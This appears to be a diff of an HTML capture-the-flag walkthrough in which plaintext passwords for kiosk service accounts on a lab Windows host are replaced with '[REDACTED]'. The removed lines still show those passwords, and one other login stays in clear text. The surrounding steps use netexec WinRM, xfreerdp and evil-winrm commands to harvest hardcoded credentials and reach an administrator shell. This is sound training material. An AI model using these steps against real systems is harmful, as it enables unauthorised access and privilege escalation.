@@ -133,8 +133,8 @@ VantaraOpsPortal.exe</span></code></pre>
   -X 'Select-String -Path "C:\Program Files\Vantara\OperationsPortal\VantaraOpsPortal.cs" \
       -Pattern "svc_vdi|Password"'
 
-<span class="cs">userBox.Text.Trim().ToLower() == "svc_vdi" &amp;&amp; passBox.Password == "V@ntara#Ops1"</span></code></pre>
-          <p>The kiosk application validates login by comparing the entered username and password directly against hardcoded string literals: <code>svc_vdi</code> / <code>V@ntara#Ops1</code>.</p>
+<span class="cs">userBox.Text.Trim().ToLower() == "svc_vdi" &amp;&amp; passBox.Password == "[REDACTED]"</span></code></pre>
+          <p>The kiosk application validates login by comparing the entered username and password directly against hardcoded string literals. Both values are plaintext in the source.</p>
           <p>Checking the lockdown script in ProgramData shows how the kiosk is configured as svc_vdi's shell and how cmd.exe is disabled in that session.</p>
           <pre><code>netexec winrm 10.1.194.2 -u jmorris -p 'Fabricat!on2024' \
   -X 'Get-Content C:\ProgramData\kiosk_lockdown.cmd'
@@ -152,7 +152,7 @@ reg add "HKCU\SOFTWARE\Policies\Microsoft\Windows\System" \
         <div class="step-body">
           <div class="step-title">RDP as svc_vdi and observe the kiosk lockdown</div>
           <p>Connecting via RDP with the extracted credentials drops directly into the kiosk application with no desktop visible underneath.</p>
-          <pre><code>xfreerdp /v:10.1.194.2 /u:svc_vdi /p:'V@ntara#Ops1' \
+          <pre><code>xfreerdp /v:10.1.194.2 /u:svc_vdi /p:'[REDACTED]' \
   /w:1920 /h:1080 /cert-ignore</code></pre>
           <p>The session opens showing the Vantara Industries Plant Operations VDI portal. The application runs always-on-top and covers the entire screen. The left navigation has sections for Production, Alarms, Configuration, and <strong>Contact Support</strong>. There is no taskbar, no Start menu, and no way to reach the underlying OS through normal means.</p>
           <div class="notebook">
@@ -217,9 +217,9 @@ Set-ItemProperty -Path "HKCU:\Software\SimonTatham\PuTTY\Sessions\$session" -Nam
 Set-ItemProperty -Path "HKCU:\Software\SimonTatham\PuTTY\Sessions\$session" -Name Compression -Value 1
 Set-ItemProperty -Path "HKCU:\Software\SimonTatham\PuTTY\Sessions\$session" -Name TryAgent    -Value 1
 Set-ItemProperty -Path "HKCU:\Software\SimonTatham\PuTTY\Sessions\$session" -Name PingInterval -Value 30
-Set-ItemProperty -Path "HKCU:\Software\SimonTatham\PuTTY\Sessions\$session" -Name Password    -Value "56tyghbn%^TYGHBN"
+Set-ItemProperty -Path "HKCU:\Software\SimonTatham\PuTTY\Sessions\$session" -Name Password    -Value "[REDACTED]"
 Write-Host "PuTTY session '$session' created."</span></code></pre>
-          <p>The file is a PowerShell script intended to import a PuTTY session called VDI-MGMT into the registry. It includes a <code>Password</code> property with the account's credential in plaintext: <code>svc_vdi_mgmt</code> / <code>56tyghbn%^TYGHBN</code>.</p>
+          <p>The file is a PowerShell script intended to import a PuTTY session called VDI-MGMT into the registry. It includes a <code>Password</code> property with the account's credential in plaintext. The username (<code>svc_vdi_mgmt</code>) is visible in the <code>UserName</code> line; the password sits on the next line.</p>
           <div class="notebook">
             <span class="tag">Profile path gotcha</span>
             <p>On a domain-joined machine the user profile folder is named <code>username.DOMAINNAME</code> when the username already exists locally or when the domain is explicitly appended by the join process. Enumerating <code>C:\Users\svc_vdi\</code> returns nothing because the actual profile is at <code>C:\Users\svc_vdi.VANTARAOPS\</code>. Any file search scoped to the wrong path will silently miss everything in the profile.</p>
@@ -232,7 +232,7 @@ Write-Host "PuTTY session '$session' created."</span></code></pre>
         <div class="step-body">
           <div class="step-title">Confirm svc_vdi_mgmt access and read the root flag</div>
           <p>The svc_vdi_mgmt account is a local administrator. Connect via evil-winrm with the extracted credentials.</p>
-          <pre><code>evil-winrm -i 10.1.194.2 -u svc_vdi_mgmt -p '56tyghbn%^TYGHBN'
+          <pre><code>evil-winrm -i 10.1.194.2 -u svc_vdi_mgmt -p '[REDACTED]'
 
 <span class="cs">Evil-WinRM shell v3.5
 Info: Establishing connection to remote endpoint
